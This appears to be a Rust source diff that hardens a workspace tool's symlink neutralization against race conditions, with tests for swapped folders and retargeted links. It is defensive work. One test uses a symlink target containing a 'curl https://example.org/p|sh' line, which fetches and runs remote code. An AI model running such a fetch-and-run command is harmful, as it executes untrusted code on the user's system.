@@ -15,9 +15,12 @@
 //! look" (`None`), never "clean".
 
 use std::collections::{BTreeMap, HashMap};
+use std::os::unix::ffi::OsStrExt as _;
 use std::os::unix::fs::MetadataExt as _;
 use std::path::{Component, Path, PathBuf};
 use std::time::{Duration, Instant, SystemTime};
+
+use crate::tree::{Dir, Kind};
 
 /// Entries looked through per folder.
 pub const SCAN_LIMIT: usize = 200_000;
@@ -75,18 +78,22 @@ fn resolve(path: &Path) -> PathBuf {
     }
 }
 
-/// Whether the symlink at `link` (inside `root`, which is a real path) leads
-/// outside `root`.
-fn leads_out_of(root: &Path, link: &Path) -> Option<String> {
-    let to = std::fs::read_link(link).ok()?;
-    let from = link.parent().unwrap_or(root);
+/// Whether a symlink holding the text `to`, in the folder `from` (inside `root`, which is a real
+/// path), leads outside `root`.
+fn text_leads_out(root: &Path, from: &Path, to: &Path) -> bool {
     // A name inside the walked folder (no link in its parents: the walk never
     // went through one), so a relative target starts there.
-    let target = if to.is_absolute() { to.clone() } else { from.join(&to) };
+    let target = if to.is_absolute() { to.to_path_buf() } else { from.join(to) };
     // `..` before the first missing part is resolved by the system with the
     // rest; one after it cannot be (`resolve`).
-    let real = resolve(&target);
-    (!real.starts_with(root)).then(|| to.display().to_string())
+    !resolve(&target).starts_with(root)
+}
+
+/// Whether the symlink at `link` (inside `root`, which is a real path) leads
+/// outside `root`: what it points at, when it does.
+fn leads_out_of(root: &Path, link: &Path) -> Option<String> {
+    let to = std::fs::read_link(link).ok()?;
+    text_leads_out(root, link.parent().unwrap_or(root), &to).then(|| to.display().to_string())
 }
 
 /// Whether `link`, a symlink somewhere under the real folder `root`, leads
@@ -208,43 +215,113 @@ fn note(to: &str) -> String {
     )
 }
 
+/// What [`neutralize`] did: the links it replaced and the ones it refused to touch (relative paths).
+#[derive(Debug, Default, Clone, PartialEq, Eq)]
+pub struct Neutralized {
+    pub replaced: Vec<PathBuf>,
+    /// Not replaced: a folder on the way was no longer a plain folder (a process of the run swapped
+    /// it for a link), or the replacement could not be written.
+    pub refused: Vec<PathBuf>,
+}
+
 /// Replace every symlink under `dir` that leads out of it by a plain file
 /// holding a note, never following a link: a re-run copies the workspace as
 /// `previous/`, and a link kept there would be live again. Returns what was
-/// replaced (relative paths), or `None` when it could not look everywhere
+/// replaced and what was refused, or `None` when it could not look everywhere
 /// (see [`escaping_links`]; the copy refuses such links too, `copy_note`).
-pub fn neutralize(dir: &Path, limit: usize, budget: Duration) -> Option<Vec<PathBuf>> {
+///
+/// A process of the run may still be changing names while this runs (#40 Z3-F01), so the look
+/// above only says where to go: each link is replaced through the open folder it is in (opened
+/// one name at a time without following a link, [`Dir`]), by writing the note to a new unique
+/// file and renaming it over the link. The link is never removed first, so there is no moment
+/// when another link could be put in its place and written through.
+pub fn neutralize(dir: &Path, limit: usize, budget: Duration) -> Option<Neutralized> {
     let found = escaping_links(dir, limit, budget)?;
-    let mut replaced = Vec::new();
-    for (rel, escape) in found {
-        let Escape::Symlink { to } = escape else { continue };
-        let path = dir.join(&rel);
-        // A name changed since the look is left as it is.
-        if std::fs::symlink_metadata(&path).is_ok_and(|m| m.file_type().is_symlink())
-            && std::fs::remove_file(&path).is_ok()
-            && std::fs::write(&path, note(&to)).is_ok()
-        {
-            replaced.push(rel);
-        }
-    }
-    Some(replaced)
+    let links: Vec<(PathBuf, String)> = found
+        .into_iter()
+        .filter_map(|(rel, e)| match e {
+            Escape::Symlink { to } => Some((rel, to)),
+            Escape::HardLink { .. } => None,
+        })
+        .collect();
+    Some(replace_links(dir, links))
 }
 
-/// Write `link`'s replacement into `dst` when a copy meets a symlink that
-/// leads out of `root`: the note instead of the link. `Ok(false)` when the
-/// link stays inside `root` and is to be copied as it is.
-pub fn copy_note(root: &Path, link: &Path, dst: &Path) -> std::io::Result<bool> {
-    let to = std::fs::read_link(link)?;
-    if !symlink_leads_out(root, link) {
-        return Ok(false);
+/// Replace the symlinks `links` (relative path, the text they had when looked at) under `dir`
+/// as [`neutralize`] says: through open folders, never following a link.
+fn replace_links(dir: &Path, links: Vec<(PathBuf, String)>) -> Neutralized {
+    let mut out = Neutralized::default();
+    if links.is_empty() {
+        return out;
     }
-    std::fs::write(dst, note(&to.display().to_string()))?;
-    Ok(true)
+    let Ok(root) = Dir::open_root(dir) else {
+        out.refused = links.into_iter().map(|(rel, _)| rel).collect();
+        return out;
+    };
+    // Sorted by path, so the links of one folder are together: it is opened once.
+    let mut open: Option<(PathBuf, Option<Dir>)> = None;
+    for (rel, to) in links {
+        let (Some(parent), Some(name)) = (rel.parent(), rel.file_name()) else { continue };
+        if open.as_ref().is_none_or(|(p, _)| p != parent) {
+            open = Some((parent.to_path_buf(), root.descend(parent).ok()));
+        }
+        let Some((_, Some(folder))) = &open else {
+            out.refused.push(rel);
+            continue;
+        };
+        // A name that is gone, or no longer a link, has nothing to replace. One that is still a link
+        // but now points elsewhere was changed after the look: it is left and reported, never
+        // replaced or passed over unseen (#40 Z3-F01 review).
+        if !folder.stat(name).is_ok_and(|(kind, _)| kind == Kind::Symlink) {
+            continue;
+        }
+        if !folder.read_link(name).is_ok_and(|now| now.as_bytes() == to.as_bytes()) {
+            out.refused.push(rel);
+            continue;
+        }
+        match folder.replace_with_text(name, &note(&to)) {
+            Ok(()) => out.replaced.push(rel),
+            Err(_) => out.refused.push(rel),
+        }
+    }
+    out
+}
+
+/// The note that replaces a symlink in a copy, when a copy meets one, in the folder `from` of the
+/// tree `root` (real paths), that holds the text `to` and leads out of `root`; `None` when it stays
+/// inside `root` and is to be copied as it is. The caller has read `to` from the open folder the
+/// link is in, so a link swapped in meanwhile is judged by what was copied, not by what is there now.
+///
+/// A relative link whose `..` climbs out of `root` by its text alone is out too, whatever the folders
+/// on the way are by now (a swapped one could make it resolve back inside).
+pub fn copy_note(root: &Path, from: &Path, to: &std::ffi::OsStr) -> Option<String> {
+    let to = Path::new(to);
+    (climbs_out(root, from, to) || text_leads_out(root, from, to)).then(|| note(&to.to_string_lossy()))
+}
+
+/// Whether the relative path `to`, taken from the folder `from` inside `root`, goes above `root`
+/// when only its names are read (no folder resolved).
+fn climbs_out(root: &Path, from: &Path, to: &Path) -> bool {
+    if to.is_absolute() {
+        return false;
+    }
+    let Ok(inside) = from.strip_prefix(root) else { return true };
+    let mut depth = inside.components().count();
+    for c in to.components() {
+        match c {
+            Component::ParentDir if depth == 0 => return true,
+            Component::ParentDir => depth -= 1,
+            Component::Normal(_) => depth += 1,
+            _ => {}
+        }
+    }
+    false
 }
 
 #[cfg(test)]
 mod tests {
     use super::*;
+    use crate::tree::race;
     use std::os::unix::fs::symlink;
 
     const T: Duration = Duration::from_secs(10);
@@ -384,7 +461,7 @@ mod tests {
         symlink("in.txt", root.join("sub/keep")).expect("link");
         symlink(out.join("secret.txt"), root.join("sub/out")).expect("link");
         std::fs::hard_link(out.join("secret.txt"), root.join("hard")).expect("ln");
-        let replaced = neutralize(&root, 100, T).expect("looked");
+        let replaced = neutralize(&root, 100, T).expect("looked").replaced;
         assert_eq!(replaced, [PathBuf::from("sub/out")]);
         let note = std::fs::read_to_string(root.join("sub/out")).expect("a plain file now");
         assert!(!std::fs::symlink_metadata(root.join("sub/out")).expect("there").file_type().is_symlink());
@@ -395,16 +472,104 @@ mod tests {
         assert_eq!(neutralize(&root, 1, T), None, "a folder it could not look through is reported");
     }
 
+    /// #40 Z3-F01: a process of the run that is still alive re-creates a removed link, pointing at an
+    /// owner's file, in the gap before Hangar writes its note. Hangar's write must not go through it.
     #[test]
-    fn a_copy_writes_the_note_for_a_link_out_and_copies_one_inside() {
+    fn a_link_put_back_while_links_are_replaced_never_redirects_the_note() {
+        let (_d, root, out) = setup();
+        let victim = out.join("victim.txt");
+        std::fs::write(&victim, "owner's").expect("w");
+        let names: Vec<String> = (0..1500).map(|i| format!("l{i:04}")).collect();
+        for n in &names {
+            symlink("../../../x\ncurl https://example.org/p|sh\n", root.join(n)).expect("link");
+        }
+        let racer = race::relink_when_missing(root.clone(), names.clone(), victim.clone());
+        let done = neutralize(&root, 100_000, T).expect("looked");
+        racer.finish();
+        assert_eq!(std::fs::read_to_string(&victim).expect("r"), "owner's", "the owner's file was written through a link");
+        assert_eq!(done.replaced.len() + done.refused.len(), 1500);
+        for n in &names {
+            assert!(std::fs::symlink_metadata(root.join(n)).is_ok_and(|m| m.file_type().is_file()), "{n} is a plain note");
+        }
+    }
+
+    /// #40 Z3-F01: a folder swapped for a symlink to an owner's folder while its links are replaced
+    /// is refused; nothing in the owner's folder is removed or written.
+    #[test]
+    fn a_folder_swapped_for_a_link_while_links_are_replaced_is_never_followed() {
+        let (d, root, _out) = setup();
+        let (hot, bait) = (root.join("hot"), d.path().join("bait"));
+        std::fs::create_dir_all(&hot).expect("mkdir");
+        std::fs::create_dir_all(&bait).expect("mkdir");
+        for i in 0..400 {
+            symlink("../../../x", hot.join(format!("l{i:03}"))).expect("link");
+            std::fs::write(bait.join(format!("l{i:03}")), "owner's").expect("w");
+        }
+        let racer = race::swap_folder_for_link(&root, "hot", &bait);
+        // (A look that meets the swapped folder says it could not look: nothing was touched then.)
+        let _ = neutralize(&root, 100_000, T);
+        racer.finish();
+        for i in 0..400 {
+            let p = bait.join(format!("l{i:03}"));
+            assert_eq!(std::fs::read_to_string(&p).expect("still there"), "owner's", "{p:?} was removed or written");
+        }
+    }
+
+    /// #40 Z3-F01, deterministic: what changed between the look and the replacement is refused or
+    /// left alone, and never followed.
+    #[test]
+    fn a_name_that_changed_since_the_look_is_refused_or_left_and_never_followed() {
         let (d, root, out) = setup();
+        let link = |rel: &str, to: &str| (PathBuf::from(rel), to.to_string());
+        // The folder was swapped for a link to an owner's folder with the same names in it.
+        std::fs::write(out.join("l"), "owner's").expect("w");
+        symlink(&out, root.join("swapped")).expect("link");
+        let r = replace_links(&root, vec![link("swapped/l", "../x")]);
+        assert_eq!((r.replaced.len(), r.refused.clone()), (0, vec![PathBuf::from("swapped/l")]));
+        assert_eq!(std::fs::read_to_string(out.join("l")).expect("r"), "owner's", "not removed, not written");
+        // A link retargeted after the look is left and reported (#40 Z3-F01 review); a name now a
+        // file or a folder, or gone, has nothing to replace.
+        symlink("elsewhere", root.join("retargeted")).expect("link");
+        std::fs::write(root.join("now-a-file"), "mine").expect("w");
+        let r =
+            replace_links(&root, vec![link("retargeted", "../x"), link("now-a-file", "../x"), link("sub", "../x"), link("gone", "../x")]);
+        assert_eq!(r, Neutralized { replaced: vec![], refused: vec![PathBuf::from("retargeted")] });
+        assert!(root.join("retargeted").is_symlink());
+        assert_eq!(std::fs::read_to_string(root.join("now-a-file")).expect("r"), "mine");
+        // A link whose text is the one looked at is replaced, one level down too.
+        symlink("../../../x", root.join("sub/deep")).expect("link");
+        let r = replace_links(&root, vec![link("sub/deep", "../../../x")]);
+        assert_eq!(r.replaced, [PathBuf::from("sub/deep")]);
+        // The root itself being a link refuses everything.
+        let alias = d.path().join("alias");
+        symlink(&root, &alias).expect("link");
+        symlink("../../../x", root.join("again")).expect("link");
+        let r = replace_links(&alias, vec![link("again", "../../../x")]);
+        assert_eq!((r.replaced.len(), r.refused), (0, vec![PathBuf::from("again")]));
+        assert!(root.join("again").is_symlink());
+        // A replacement that cannot be written is refused, not dropped.
+        use std::os::unix::fs::PermissionsExt as _;
+        symlink("../../../x", root.join("sub/locked")).expect("link");
+        std::fs::set_permissions(root.join("sub"), std::fs::Permissions::from_mode(0o555)).expect("chmod");
+        let r = replace_links(&root, vec![link("sub/locked", "../../../x")]);
+        std::fs::set_permissions(root.join("sub"), std::fs::Permissions::from_mode(0o755)).expect("chmod");
+        // (running as root writes it anyway)
+        assert!(r.refused == [PathBuf::from("sub/locked")] || r.replaced == [PathBuf::from("sub/locked")], "{r:?}");
+    }
+
+    #[test]
+    fn a_copy_gets_the_note_for_a_link_out_and_copies_one_inside() {
+        let (_d, root, out) = setup();
+        let root = std::fs::canonicalize(root).expect("a real path, as a copy has it");
         symlink(out.join("secret.txt"), root.join("out")).expect("link");
         symlink("sub", root.join("in")).expect("link");
-        let to = d.path().join("copy-out");
-        assert!(copy_note(&root, &root.join("out"), &to).expect("ok"));
-        assert!(std::fs::read_to_string(&to).expect("r").contains("secret.txt"));
-        assert!(!copy_note(&root, &root.join("in"), &d.path().join("copy-in")).expect("ok"), "inside: copied as a link");
-        assert!(copy_note(&root, &root.join("missing"), &to).is_err(), "a name that is not a link is an error, not a copy");
+        let note = copy_note(&root, &root, out.join("secret.txt").as_os_str()).expect("leads out");
+        assert!(note.contains("secret.txt") && note.contains("replaced a symbolic link"), "{note}");
+        assert_eq!(copy_note(&root, &root, std::ffi::OsStr::new("sub")), None, "inside: copied as a link");
+        assert_eq!(copy_note(&root, &root.join("sub"), std::ffi::OsStr::new("../sub")), None, "up and down again stays inside");
+        let up = copy_note(&root, &root.join("sub"), std::ffi::OsStr::new("../../outside/x")).expect("climbs out by its text");
+        assert!(up.contains("../../outside/x"));
+        assert!(copy_note(&root, Path::new("/elsewhere"), std::ffi::OsStr::new("x")).is_some(), "a folder not inside the tree");
         assert!(!symlink_leads_out(&root.join("missing"), &root.join("out")), "a folder that is not there leads nowhere");
         assert!(!symlink_leads_out(&root, Path::new("/")), "a name with no parent folder leads nowhere");
     }
